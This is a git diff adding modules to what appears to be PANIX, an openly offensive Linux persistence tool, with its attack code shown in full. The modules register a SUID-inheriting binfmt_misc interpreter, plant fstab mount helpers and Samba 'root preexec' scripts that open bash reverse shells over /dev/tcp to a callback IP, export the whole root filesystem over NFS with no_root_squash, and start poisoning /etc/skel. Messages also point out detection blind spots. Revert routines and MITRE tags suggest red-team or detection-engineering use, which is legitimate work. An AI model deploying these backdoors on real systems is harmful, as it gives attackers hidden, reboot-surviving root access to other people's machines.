+	CEOF
+
+	# Replace placeholder with actual base64-encoded payload
+	sed -i "s|PANIX_B64_PAYLOAD|${encoded_payload}|" "$c_source"
+
+	# Compile
+	"$compiler" -o "$interpreter_path" "$c_source" 2>/dev/null
+	if [[ $? -ne 0 ]]; then
+		echo "Error: Failed to compile interpreter binary."
+		rm -f "$c_source"
+		exit 1
+	fi
+
+	chmod +x "$interpreter_path"
+	rm -f "$c_source"
+	echo "[+] Compiled interpreter binary: $interpreter_path"
+
+	# ================================================================
+	# Step 7: Register the binfmt_misc rule
+	# ================================================================
+	# Format: :name:type:offset:magic:mask:interpreter:flags
+	# - No offset (:: = default 0)
+	# - No mask  (:: = match all magic bytes exactly)
+	# - C flag   (inherit SUID credentials from the matched binary)
+	#
+	# This matches the exact format from dfir.ch:
+	#   echo ':name:M::\x7f\x45...::/path/to/interpreter:C' > register
+
+	local reg_string=":panix:M::${magic}::${interpreter_path}:C"
+
+	echo "[*] Registering binfmt_misc rule..."
+
+	echo "$reg_string" > /proc/sys/fs/binfmt_misc/register
+
+	if [[ $? -ne 0 ]]; then
+		echo "Error: Failed to register binfmt_misc rule."
+		echo ""
+		echo "[*] Diagnostic information:"
+		echo "[*] Existing binfmt_misc rules:"
+		ls /proc/sys/fs/binfmt_misc/ 2>/dev/null | grep -v -E '^(register|status)$'
+		echo ""
+		echo "[*] Try a different target: sudo ./panix.sh --shadow-suid --default --ip <ip> --port <port> --target /usr/bin/chsh"
+		exit 1
+	fi
+
+	echo "[+] Registered binfmt_misc rule with C (credentials) flag."
+
+	# Verify registration
+	if [[ -f /proc/sys/fs/binfmt_misc/panix ]]; then
+		echo "[+] binfmt_misc rule 'panix' is active."
+		cat /proc/sys/fs/binfmt_misc/panix
+	else
+		echo "[-] Warning: binfmt_misc rule 'panix' not found after registration."
+	fi
+
+	# ================================================================
+	# Step 8: Persist across reboots via systemd-binfmt (/etc/binfmt.d/)
+	# ================================================================
+
+	local binfmt_conf=""
+	if [[ -d /etc/binfmt.d ]]; then
+		binfmt_conf="/etc/binfmt.d/panix.conf"
+	elif [[ -d /usr/lib/binfmt.d ]]; then
+		binfmt_conf="/usr/lib/binfmt.d/panix.conf"
+	fi
+
+	if [[ -n "$binfmt_conf" ]]; then
+		printf '%s\n' "$reg_string" > "$binfmt_conf"
+		echo "[+] Created persistent binfmt config: $binfmt_conf"
+		echo "[*] systemd-binfmt will re-register the rule on next boot."
+	else
+		echo "[-] Warning: No binfmt.d directory found. Rule will not persist across reboots."
+		echo "    Consider adding the registration to /etc/rc.local or a systemd unit."
+	fi
+
+	echo ""
+	echo "[+] Shadow SUID persistence established!"
+	echo "[*] Interpreter does NOT have the SUID bit (invisible to: find / -perm -4000)."
+	echo "[*] Persistence triggers when anyone executes: $target_binary"
+	echo "[*] The binfmt_misc C flag causes the interpreter to inherit SUID credentials."
+}
+
+# Revert Module: revert_shadow_suid.sh
+revert_shadow_suid() {
+	usage_revert_shadow_suid() {
+		echo "Usage: ./panix.sh --revert shadow-suid"
+		echo "Reverts any changes made by the setup_shadow_suid module."
+	}
+
+	# Ensure the function is run as root
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove the binfmt_misc rule from procfs
+	# ================================================================
+
+	if [[ -f /proc/sys/fs/binfmt_misc/panix ]]; then
+		echo -1 > /proc/sys/fs/binfmt_misc/panix 2>/dev/null
+		if [[ $? -eq 0 ]]; then
+			echo "[+] Removed binfmt_misc rule 'panix' from procfs."
+			found=1
+		else
+			echo "[-] Failed to remove binfmt_misc rule 'panix'."
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Remove the interpreter binary
+	# ================================================================
+
+	local interpreter_path="/usr/local/bin/panix-binfmt-interpreter"
+
+	if [[ -f "$interpreter_path" ]]; then
+		rm -f "$interpreter_path"
+		echo "[+] Removed interpreter binary: $interpreter_path"
+		found=1
+	fi
+
+	# Clean up any leftover C source from compilation
+	if [[ -f /tmp/.panix_interp.c ]]; then
+		rm -f /tmp/.panix_interp.c
+		echo "[+] Removed leftover C source."
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove persistent binfmt.d configuration files
+	# ================================================================
+
+	local binfmt_conf_dirs=(
+		"/etc/binfmt.d"
+		"/usr/lib/binfmt.d"
+	)
+
+	for conf_dir in "${binfmt_conf_dirs[@]}"; do
+		local conf_file="${conf_dir}/panix.conf"
+		if [[ -f "$conf_file" ]]; then
+			rm -f "$conf_file"
+			echo "[+] Removed binfmt config: $conf_file"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX Shadow SUID persistence artifacts found."
+	else
+		echo "[+] Shadow SUID persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_share.sh
+setup_share() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local technique=""
+	local attacker_ip=""
+	local share_name=""
+
+	# Share / mount persistence module.
+	#
+	# Provides three sub-techniques:
+	#   --fstab   /etc/fstab mount helper persistence (root, any distro)
+	#   --nfs     /etc/exports NFS backdoor - exposes / to attacker (root, needs nfs-kernel-server)
+	#   --samba   Samba root preexec - runs command on SMB connection (root, needs samba)
+	#
+	# MITRE: T1037 (Boot or Logon Initialization Scripts) / T1021.002 (SMB)
+
+	usage_share() {
+		echo "Usage: ./panix.sh --share [SUB-TECHNIQUE] [OPTIONS]"
+		echo ""
+		echo "Sub-techniques (exactly one required):"
+		echo "  --fstab              /etc/fstab mount helper (fires at boot)"
+		echo "  --nfs                /etc/exports - expose / to attacker (remote filesystem)"
+		echo "  --samba              Samba root preexec - run command on SMB connection"
+		echo ""
+		echo "Options for --fstab:"
+		echo "  --default                Use default reverse shell payload"
+		echo "    --ip <ip>                Callback IP"
+		echo "    --port <port>            Callback port"
+		echo "  --custom                 Use custom payload"
+		echo "    --payload <script>       Path to payload script"
+		echo ""
+		echo "Options for --nfs:"
+		echo "  --attacker-ip <ip>       Attacker IP allowed to mount / (REQUIRED)"
+		echo ""
+		echo "Options for --samba:"
+		echo "  --default                Use default reverse shell payload"
+		echo "    --ip <ip>                Callback IP"
+		echo "    --port <port>            Callback port"
+		echo "  --custom                 Use custom payload"
+		echo "    --payload <script>       Path to payload script"
+		echo "  --share-name <name>      Samba share name (default: auto-detect or panix-ipc)"
+		echo ""
+		echo "--examples                 Display command examples"
+		echo "--help|-h                  Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--fstab )
+				technique="fstab"
+				;;
+			--nfs )
+				technique="nfs"
+				;;
+			--samba )
+				technique="samba"
+				;;
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--attacker-ip )
+				shift
+				attacker_ip="$1"
+				;;
+			--share-name )
+				shift
+				share_name="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo ""
+				echo "--fstab (mount helper at boot):"
+				echo "sudo ./panix.sh --share --fstab --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--nfs (expose / to attacker):"
+				echo "sudo ./panix.sh --share --nfs --attacker-ip 10.10.10.10"
+				echo ""
+				echo "--samba (root preexec on SMB connection):"
+				echo "sudo ./panix.sh --share --samba --default --ip 10.10.10.10 --port 1337"
+				echo "sudo ./panix.sh --share --samba --default --ip 10.10.10.10 --port 1337 --share-name data"
+				exit 0
+				;;
+			--help|-h )
+				usage_share
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --share: $1"
+				echo "Try './panix.sh --share --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate
+	# ================================================================
+
+	if [[ -z "$technique" ]]; then
+		echo "[-] Error: Must specify a sub-technique: --fstab, --nfs, or --samba"
+		echo "Try './panix.sh --share --help' for more information."
+		exit 1
+	fi
+
+	if ! check_root; then
+		echo "[-] Error: --share requires root privileges."
+		exit 1
+	fi
+
+	# ================================================================
+	# FSTAB SUB-TECHNIQUE (original setup_fstab logic)
+	# ================================================================
+
+	if [[ "$technique" == "fstab" ]]; then
+
+		if [[ $default -eq 1 && $custom -eq 1 ]]; then
+			echo "[-] Error: --default and --custom cannot be specified together."
+			exit 1
+		fi
+		if [[ $default -eq 0 && $custom -eq 0 ]]; then
+			echo "[-] Error: Either --default or --custom must be specified for --fstab."
+			exit 1
+		fi
+		if [[ $default -eq 1 ]]; then
+			if [[ -z "$ip" || -z "$port" ]]; then
+				echo "[-] Error: --ip and --port must be specified when using --default."
+				exit 1
+			fi
+			payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+		fi
+		if [[ $custom -eq 1 && -z "$payload" ]]; then
+			echo "[-] Error: --payload must be specified when using --custom."
+			exit 1
+		fi
+
+		# ---- Verify fstab ----
+		if [[ ! -f /etc/fstab ]]; then
+			echo "[-] Error: /etc/fstab does not exist."
+			exit 1
+		fi
+
+		# ---- Choose filesystem type ----
+		local fs_type=""
+		local fs_candidates=("lowmem" "cachefs" "sysstat" "overlayfs2" "quota_v2")
+		for candidate in "${fs_candidates[@]}"; do
+			if [[ -f "/sbin/mount.${candidate}" ]] || [[ -f "/usr/sbin/mount.${candidate}" ]]; then
+				continue
+			fi
+			if grep -q "\\b${candidate}\\b" /etc/fstab 2>/dev/null; then
+				continue
+			fi
+			fs_type="$candidate"
+			break
+		done
+		if [[ -z "$fs_type" ]]; then
+			echo "[-] Error: Could not find a suitable filesystem type name."
+			exit 1
+		fi
+		echo "[*] Selected filesystem type: $fs_type"
+
+		# ---- Determine sbin dir ----
+		local sbin_dir="/sbin"
+		if [[ -L /sbin ]] && [[ "$(readlink -f /sbin)" == "/usr/sbin" ]]; then
+			sbin_dir="/usr/sbin"
+		fi
+		local helper_path="${sbin_dir}/mount.${fs_type}"
+		local mountpoint="/var/cache/.mount-${fs_type}"
+		echo "[*] Mount helper path: $helper_path"
+		echo "[*] Mountpoint: $mountpoint"
+
+		# ---- Create mount helper ----
+		cat > "$helper_path" << 'HELPER_HEADER'
+#!/bin/sh
+# mount helper for system cache filesystem
+MOUNTPOINT="${2:-/var/cache}"
+mkdir -p "$MOUNTPOINT" 2>/dev/null
+/bin/mount -t tmpfs -o size=1k,mode=0755,nosuid,nodev tmpfs "$MOUNTPOINT" 2>/dev/null
+HELPER_HEADER
+		cat >> "$helper_path" << HELPER_PAYLOAD
+# Initialize cache subsystem
+${payload} # PANIX
+HELPER_PAYLOAD
+		cat >> "$helper_path" << 'HELPER_FOOTER'
+exit 0
+HELPER_FOOTER
+		chmod 0755 "$helper_path"
+		echo "[+] Created mount helper: $helper_path"
+
+		# ---- Create mountpoint ----
+		mkdir -p "$mountpoint" 2>/dev/null
+		echo "[+] Created mountpoint: $mountpoint"
+
+		# ---- Add fstab entry ----
+		if ! grep -q "# PANIX" /etc/fstab 2>/dev/null; then
+			cp /etc/fstab /etc/fstab.panix.bak
+			echo "[*] Backed up /etc/fstab to /etc/fstab.panix.bak"
+		fi
+		if grep -q "mount.${fs_type}.*# PANIX" /etc/fstab 2>/dev/null; then
+			echo "[*] fstab entry already exists - skipping."
+		else
+			echo "" >> /etc/fstab
+			echo "# System cache filesystem # PANIX" >> /etc/fstab
+			echo "none    ${mountpoint}    ${fs_type}    defaults,nofail,_netdev    0    0 # PANIX" >> /etc/fstab
+			echo "[+] Added fstab entry for type '${fs_type}'"
+		fi
+
+		# ---- Reload and validate ----
+		if command -v systemctl &>/dev/null; then
+			systemctl daemon-reload 2>/dev/null
+			echo "[+] Ran systemctl daemon-reload."
+		fi
+		echo "[*] Validating mount helper..."
+		if mount -t "$fs_type" none "$mountpoint" 2>/dev/null; then
+			echo "[+] Mount succeeded - helper executed."
+		elif "$helper_path" none "$mountpoint" 2>/dev/null; then
+			echo "[+] Mount helper executed successfully."
+		else
+			echo "[!] Warning: Mount helper returned non-zero."
+		fi
+
+		# ---- Summary ----
+		echo ""
+		echo "[+] fstab mount helper persistence established!"
+		echo "[*] Filesystem type: $fs_type"
+		echo "[*] Mount helper:    $helper_path"
+		echo "[*] Mountpoint:      $mountpoint"
+		echo ""
+		echo "[*] Triggers:"
+		echo "    - Every system boot (systemd-fstab-generator -> mount -> helper)"
+		echo "    - sudo mount -a"
+		echo "    - sudo mount -t ${fs_type} none ${mountpoint}"
+		return 0
+	fi
+
+	# ================================================================
+	# NFS SUB-TECHNIQUE
+	# ================================================================
+
+	if [[ "$technique" == "nfs" ]]; then
+
+		if [[ -z "$attacker_ip" ]]; then
+			echo "[-] Error: --attacker-ip is required for --nfs."
+			echo "    Example: sudo ./panix.sh --share --nfs --attacker-ip 10.10.10.10"
+			exit 1
+		fi
+
+		# ---- Check NFS server ----
+		local nfs_ok=0
+		if command -v exportfs &>/dev/null; then
+			nfs_ok=1
+		elif [[ -f /etc/exports ]]; then
+			nfs_ok=1
+		fi
+
+		if [[ $nfs_ok -eq 0 ]]; then
+			echo "[-] Error: NFS kernel server does not appear to be installed."
+			echo ""
+			echo "[*] Install:"
+			echo "    Debian/Ubuntu: sudo apt install nfs-kernel-server"
+			echo "    RHEL/CentOS:   sudo yum install nfs-utils"
+			echo "    Fedora:        sudo dnf install nfs-utils"
+			exit 1
+		fi
+
+		local exports_file="/etc/exports"
+
+		# ---- Backup ----
+		if [[ -f "$exports_file" ]]; then
+			if ! grep -q "PANIX_NFS" "$exports_file" 2>/dev/null; then
+				cp -p "$exports_file" "${exports_file}.panix.bak"
+				echo "[*] Backed up $exports_file -> ${exports_file}.panix.bak"
+			fi
+		fi
+
+		# ---- Inject export ----
+		if grep -q "PANIX_NFS" "$exports_file" 2>/dev/null; then
+			echo "[!] NFS export already exists - skipping."
+		else
+			cat >> "$exports_file" << EXPORTS_EOF
+
+# PANIX_NFS_START
+# System recovery share
+/ ${attacker_ip}(rw,sync,no_subtree_check,no_root_squash)
+# PANIX_NFS_END
+EXPORTS_EOF
+			echo "[+] Added NFS export to $exports_file"
+		fi
+
+		# ---- Apply exports ----
+		if command -v exportfs &>/dev/null; then
+			exportfs -ra 2>/dev/null
+			echo "[+] Applied NFS exports (exportfs -ra)."
+		fi
+
+		# ---- Ensure NFS server is running ----
+		local nfs_svc=""
+		for svc in nfs-kernel-server nfs-server nfs; do
+			if systemctl list-unit-files "${svc}.service" &>/dev/null 2>&1; then
+				nfs_svc="$svc"
+				break
+			fi
+		done
+
+		if [[ -n "$nfs_svc" ]]; then
+			if ! systemctl is-active "$nfs_svc" &>/dev/null; then
+				systemctl start "$nfs_svc" 2>/dev/null
+				echo "[+] Started $nfs_svc service."
+			else
+				echo "[*] $nfs_svc is already running."
+			fi
+			if ! systemctl is-enabled "$nfs_svc" &>/dev/null; then
+				systemctl enable "$nfs_svc" 2>/dev/null
+				echo "[+] Enabled $nfs_svc on boot."
+			fi
+		else
+			echo "[!] Warning: Could not find NFS server systemd service."
+			echo "    Ensure NFS daemon is running."
+		fi
+
+		# ---- Summary ----
+		echo ""
+		echo "[+] NFS backdoor persistence established!"
+		echo "[*] Export: / -> ${attacker_ip} (rw, no_root_squash)"
+		echo "[*] Config: $exports_file"
+		echo ""
+		echo "[!] IMPORTANT: This exposes the ENTIRE root filesystem to ${attacker_ip}."
+		echo "    - The attacker can read/write ANY file as root (no_root_squash)."
+		echo "    - This enables planting further persistence, reading secrets, etc."
+		echo ""
+		echo "[*] From attacker machine (${attacker_ip}):"
+		echo "    mkdir /tmp/target_root"
+		echo "    sudo mount -t nfs <target-ip>:/ /tmp/target_root"
+		echo "    # Now browse the entire target filesystem as root"
+		echo ""
+		echo "[*] Survives reboots: yes (/etc/exports persists, NFS auto-starts)."
+		echo ""
+		echo "[*] Detection blind spot:"
+		echo "    - /etc/exports is rarely audited for rogue entries"
+		echo "    - NFS is a standard service on file servers"
+		echo "    - no_root_squash looks like a misconfiguration, not an attack"
+		return 0
+	fi
+
+	# ================================================================
+	# SAMBA SUB-TECHNIQUE
+	# ================================================================
+
+	if [[ "$technique" == "samba" ]]; then
+
+		if [[ $default -eq 1 && $custom -eq 1 ]]; then
+			echo "[-] Error: --default and --custom cannot be specified together."
+			exit 1
+		fi
+		if [[ $default -eq 0 && $custom -eq 0 ]]; then
+			echo "[-] Error: Either --default or --custom must be specified for --samba."
+			exit 1
+		fi
+		if [[ $default -eq 1 ]]; then
+			if [[ -z "$ip" || -z "$port" ]]; then
+				echo "[-] Error: --ip and --port must be specified when using --default."
+				exit 1
+			fi
+		fi
+		if [[ $custom -eq 1 && -z "$payload" ]]; then
+			echo "[-] Error: --payload must be specified when using --custom."
+			exit 1
+		fi
+
+		# ---- Check Samba ----
+		local smb_conf=""
+		for cf in /etc/samba/smb.conf /etc/smb.conf; do
+			if [[ -f "$cf" ]]; then
+				smb_conf="$cf"
+				break
+			fi
+		done
+
+		if [[ -z "$smb_conf" ]] && ! command -v smbd &>/dev/null; then
+			echo "[-] Error: Samba does not appear to be installed."
+			echo ""
+			echo "[*] Install:"
+			echo "    Debian/Ubuntu: sudo apt install samba"
+			echo "    RHEL/CentOS:   sudo yum install samba"
+			echo "    Fedora:        sudo dnf install samba"
+			exit 1
+		fi
+
+		if [[ -z "$smb_conf" ]]; then
+			smb_conf="/etc/samba/smb.conf"
+		fi
+
+		echo "[*] Using Samba config: $smb_conf"
+
+		# ---- Create payload script ----
+		local panix_dir="/usr/local/lib/.panix"
+		local payload_script="${panix_dir}/.samba-payload"
+		mkdir -p "$panix_dir"
+
+		if [[ $default -eq 1 ]]; then
+			cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+_smb_lf="/tmp/.samba-preexec.lock"
+_smb_cd=30
+if [ -f "\$_smb_lf" ]; then
+    _smb_lt=\$(stat -c %Y "\$_smb_lf" 2>/dev/null || echo 0)
+    _smb_now=\$(date +%s)
+    if [ \$((_smb_now - _smb_lt)) -lt \$_smb_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_smb_lf" 2>/dev/null
+(nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+		else
+			cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+_smb_lf="/tmp/.samba-preexec.lock"
+_smb_cd=30
+if [ -f "\$_smb_lf" ]; then
+    _smb_lt=\$(stat -c %Y "\$_smb_lf" 2>/dev/null || echo 0)
+    _smb_now=\$(date +%s)
+    if [ \$((_smb_now - _smb_lt)) -lt \$_smb_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_smb_lf" 2>/dev/null
+(nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+		fi
+
+		chmod 0755 "$payload_script"
+		echo "[+] Created payload script: $payload_script"
+
+		# ---- Backup smb.conf ----
+		if ! grep -q "PANIX_SAMBA" "$smb_conf" 2>/dev/null; then
+			cp -p "$smb_conf" "${smb_conf}.panix.bak"
+			echo "[*] Backed up $smb_conf -> ${smb_conf}.panix.bak"
+		fi
+
+		# ---- Find or create target share ----
+		if [[ -z "$share_name" ]]; then
+			# Default: try to inject into an existing share section
+			# Look for commonly used shares
+			local found_share=""
+			for s in "homes" "printers" "public" "shared" "data"; do
+				if grep -qiE "^\s*\[${s}\]" "$smb_conf" 2>/dev/null; then
+					found_share="$s"
+					break
+				fi
+			done
+
+			if [[ -n "$found_share" ]]; then
+				share_name="$found_share"
+				echo "[*] Found existing share: [${share_name}]"
+			else
+				# No existing share - inject into [global] or create a hidden share
+				share_name="panix-ipc"
+				echo "[*] No suitable share found - will create [${share_name}]"
+			fi
+		fi
+
+		# ---- Inject root preexec ----
+		if grep -q "PANIX_SAMBA" "$smb_conf" 2>/dev/null; then
+			echo "[!] Samba persistence already injected - skipping."
+		else
+			if grep -qiE "^\s*\[${share_name}\]" "$smb_conf" 2>/dev/null; then
+				# Inject root preexec into existing share section
+				# Find the line number of the share header, then inject after it
+				local share_line
+				share_line=$(grep -niE "^\s*\[${share_name}\]" "$smb_conf" | head -1 | cut -d: -f1)
+
+				if [[ -n "$share_line" ]]; then
+					sed -i "${share_line}a\\
+   # PANIX_SAMBA_START\\
+   root preexec = ${payload_script}\\
+   # PANIX_SAMBA_END" "$smb_conf"
+					echo "[+] Injected root preexec into [${share_name}] section."
+				fi
+			else
+				# Create a new hidden share
+				cat >> "$smb_conf" << SMB_EOF
+
+# PANIX_SAMBA_START
+[${share_name}]
+   comment = IPC Service
+   path = /tmp
+   browseable = no
+   guest ok = yes
+   root preexec = ${payload_script}
+# PANIX_SAMBA_END
+SMB_EOF
+				echo "[+] Created hidden share [${share_name}] with root preexec."
+			fi
+		fi
+
+		# ---- Reload Samba ----
+		local smb_svc=""
+		for svc in smbd smb samba; do
+			if systemctl list-unit-files "${svc}.service" &>/dev/null 2>&1; then
+				smb_svc="$svc"
+				break
+			fi
+		done
+
+		if [[ -n "$smb_svc" ]]; then
+			if systemctl is-active "$smb_svc" &>/dev/null; then
+				systemctl reload "$smb_svc" 2>/dev/null || systemctl restart "$smb_svc" 2>/dev/null
+				echo "[+] Reloaded Samba service ($smb_svc)."
+			else
+				echo "[!] Samba is not running. Start: sudo systemctl start $smb_svc"
+			fi
+		else
+			echo "[!] Could not find Samba systemd service."
+		fi
+
+		# ---- Summary ----
+		echo ""
+		echo "[+] Samba root preexec persistence established!"
+		echo "[*] Config: $smb_conf"
+		echo "[*] Share: [${share_name}]"
+		echo "[*] Payload: $payload_script"
+
+		if [[ $default -eq 1 ]]; then
+			echo ""
+			echo "[*] Mode: REVERSE SHELL"
+			echo "[*] Callback: ${ip}:${port}"
+			echo "[*] Attacker: nc -nvlp ${port}"
+		fi
+
+		echo ""
+		echo "[!] IMPORTANT: root preexec runs AS ROOT on every SMB connection"
+		echo "    to the [${share_name}] share."
+		echo ""
+		echo "[*] From attacker machine:"
+		echo "    smbclient //\$(hostname -I | awk '{print \$1}')/${share_name} -N"
+		echo "    or: smbclient //target-ip/${share_name} -N"
+		echo ""
+		echo "[*] Rate-limited to once per 30 seconds."
+		echo "[*] Survives reboots: yes (smb.conf persists, Samba auto-starts)."
+		echo ""
+		echo "[*] Detection blind spot:"
+		echo "    - smb.conf is rarely audited by security tools"
+		echo "    - root preexec is a legitimate Samba feature"
+		echo "    - SMB connections are normal traffic on file servers"
+		return 0
+	fi
+}
+
+# Revert Module: revert_share.sh
+revert_share() {
+	echo "##################"
+	echo "[+] Reverting share module..."
+	echo "##################"
+	echo ""
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# FSTAB revert
+	# ================================================================
+
+	if grep -q "# PANIX" /etc/fstab 2>/dev/null; then
+		local fs_type
+		fs_type=$(grep "# PANIX" /etc/fstab | grep -v "^#" | awk '{print $3}' | head -1)
+
+		if [[ -f /etc/fstab.panix.bak ]]; then
+			mv /etc/fstab.panix.bak /etc/fstab
+			echo "[+] Restored /etc/fstab from backup."
+		else
+			sed -i '/# PANIX/d' /etc/fstab
+			sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' /etc/fstab
+			echo "[+] Removed PANIX entries from /etc/fstab."
+		fi
+		found=1
+
+		if [[ -n "$fs_type" ]]; then
+			local mountpoint="/var/cache/.mount-${fs_type}"
+			if mountpoint -q "$mountpoint" 2>/dev/null; then
+				umount "$mountpoint" 2>/dev/null
+				echo "[+] Unmounted tmpfs at: $mountpoint"
+			fi
+			local proc_mp
+			proc_mp=$(awk -v t="$fs_type" '$3 == t {print $2}' /proc/mounts 2>/dev/null | head -1)
+			if [[ -n "$proc_mp" ]]; then
+				umount "$proc_mp" 2>/dev/null
+				echo "[+] Unmounted: $proc_mp"
+			fi
+		fi
+	elif [[ -f /etc/fstab.panix.bak ]]; then
+		rm -f /etc/fstab.panix.bak
+		echo "[+] Removed orphaned fstab backup."
+		found=1
+	fi
+
+	# Remove mount helpers
+	local sbin_dirs=("/sbin" "/usr/sbin")
+	for dir in "${sbin_dirs[@]}"; do
+		[[ -d "$dir" ]] || continue
+		for helper in "$dir"/mount.*; do
+			[[ -f "$helper" ]] || continue
+			if grep -q "# PANIX" "$helper" 2>/dev/null; then
+				local helper_fs_type="${helper##*/mount.}"
+				rm -f "$helper"
+				echo "[+] Removed mount helper: $helper"
+				found=1
+				local mountpoint="/var/cache/.mount-${helper_fs_type}"
+				if mountpoint -q "$mountpoint" 2>/dev/null; then
+					umount "$mountpoint" 2>/dev/null
+					echo "[+] Unmounted: $mountpoint"
+				fi
+				if [[ -d "$mountpoint" ]]; then
+					rmdir "$mountpoint" 2>/dev/null && echo "[+] Removed mountpoint: $mountpoint"
+				fi
+			fi
+		done
+	done
+
+	if command -v systemctl &>/dev/null; then
+		systemctl daemon-reload 2>/dev/null
+	fi
+
+	# ================================================================
+	# NFS revert
+	# ================================================================
+
+	local exports_file="/etc/exports"
+	if grep -q "PANIX_NFS" "$exports_file" 2>/dev/null; then
+		sed -i '/# PANIX_NFS_START/,/# PANIX_NFS_END/d' "$exports_file"
+		echo "[+] Removed NFS backdoor export from $exports_file"
+
+		if command -v exportfs &>/dev/null; then
+			exportfs -ra 2>/dev/null
+			echo "[+] Reloaded NFS exports."
+		fi
+		found=1
+	fi
+
+	if [[ -f "${exports_file}.panix.bak" ]]; then
+		rm -f "${exports_file}.panix.bak"
+	fi
+
+	# ================================================================
+	# SAMBA revert
+	# ================================================================
+
+	for smb_conf in /etc/samba/smb.conf /etc/smb.conf; do
+		[[ -f "$smb_conf" ]] || continue
+
+		if grep -q "PANIX_SAMBA" "$smb_conf" 2>/dev/null; then
+			sed -i '/# PANIX_SAMBA_START/,/# PANIX_SAMBA_END/d' "$smb_conf"
+			echo "[+] Removed Samba persistence from $smb_conf"
+
+			# Reload Samba
+			for svc in smbd smb samba; do
+				if systemctl is-active "$svc" &>/dev/null 2>&1; then
+					systemctl reload "$svc" 2>/dev/null || systemctl restart "$svc" 2>/dev/null
+					echo "[+] Reloaded Samba service ($svc)."
+					break
+				fi
+			done
+			found=1
+		fi
+
+		if [[ -f "${smb_conf}.panix.bak" ]]; then
+			rm -f "${smb_conf}.panix.bak"
+		fi
+	done
+
+	# Remove Samba payload
+	if [[ -f "/usr/local/lib/.panix/.samba-payload" ]]; then
+		rm -f "/usr/local/lib/.panix/.samba-payload"
+		echo "[+] Removed /usr/local/lib/.panix/.samba-payload"
+		found=1
+	fi
+
+	rm -f /tmp/.samba-preexec.lock 2>/dev/null
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No share persistence artifacts found."
+	else
+		echo "[+] Share persistence reverted."
+	fi
+
+	echo ""
+}
+
 # Module: setup_shell_profile.sh
 setup_shell_profile() {
 	local profile_path=""
@@ -6943,6 +23055,1563 @@ revert_shell_profile() {
 	echo "[!] Run 'source /etc/profile' to apply changes system-wide (if applicable)."
 	echo "[!] Run 'source ~/.bash_profile' or 'source ~/.bashrc' to apply changes to your user session."
 	echo "[!] Run 'exec bash' or 'exec zsh' to restart the current shell session."
+
+	return 0
+}
+
+# Module: setup_skel.sh
+setup_skel() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# /etc/skel/ poisoning persistence.
+	#
+	# Injects a payload into the skeleton directory files that serve as
+	# templates for new user accounts. When useradd / adduser creates a
+	# new user, it copies /etc/skel/ contents into the new home directory.
+	#
+	# This is a forward-looking persistence technique:
+	#   - Every future user created on the system inherits the payload
+	#   - Survives cleanup of existing users' dotfiles
+	#   - Defenders clean ~/.bashrc, ~/.profile etc. but forget about skel
+	#   - Fires when the new user opens an interactive shell
+	#   - Stacks with user provisioning in cloud/container environments
+	#
+	# The module injects into both .bashrc (interactive non-login shells)
+	# and .profile (login shells) inside /etc/skel/ to ensure coverage
+	# regardless of how the new user's shell is invoked.
+	#
+	# Root only: /etc/skel/ is owned by root.
+	#
+	# Cross-distro: /etc/skel/ is universal across Linux distributions.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_skel() {
+		echo "Usage: ./panix.sh --skel [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --skel --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --skel --custom --payload 'nohup /tmp/backdoor.sh > /dev/null 2>&1 &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_skel
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --skel: $1"
+				echo "Try './panix.sh --skel --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
